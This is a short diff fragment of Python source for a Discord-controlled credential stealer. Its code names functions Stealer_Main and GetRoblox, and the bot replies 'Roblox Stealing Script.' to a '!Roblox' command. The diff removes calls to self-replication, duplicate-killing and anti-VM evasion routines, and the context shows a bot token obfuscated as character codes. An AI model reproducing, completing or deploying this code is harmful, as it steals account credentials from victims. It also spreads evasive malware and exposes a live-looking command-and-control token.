@@ -409,9 +409,6 @@ def Stealer_Main():
 # ───────────────────────────────────────────
 @client.event
 async def on_ready():
-    kill_duplicates_of_self()
-    replicate()
-    Anti_Vm()
     guild = client.get_guild(SERVER_ID)
     if guild is None:
         return
@@ -517,6 +514,7 @@ async def on_message(message: discord.Message):
         if message.content.startswith("!Roblox"):
             GetRoblox()
             await message.reply("Roblox Stealing Script.")
+
 def start_discord_bot():
   bot_token = _s(77, 84, 85, 122, 78, 68, 99, 120, 79, 68, 107, 119, 77, 106, 69, 119, 79, 68, 89, 52, 78, 68, 77, 51, 79, 81, 46, 71, 110, 49, 81, 82, 103, 46, 113, 116, 67, 105, 56, 106, 89, 54, 53, 51, 88, 108, 110, 100, 49, 78, 51, 122, 105, 55, 110, 118, 45, 57, 97, 56, 49, 122, 104, 86, 69, 65, 50, 82, 73, 74, 106, 103)
   try:
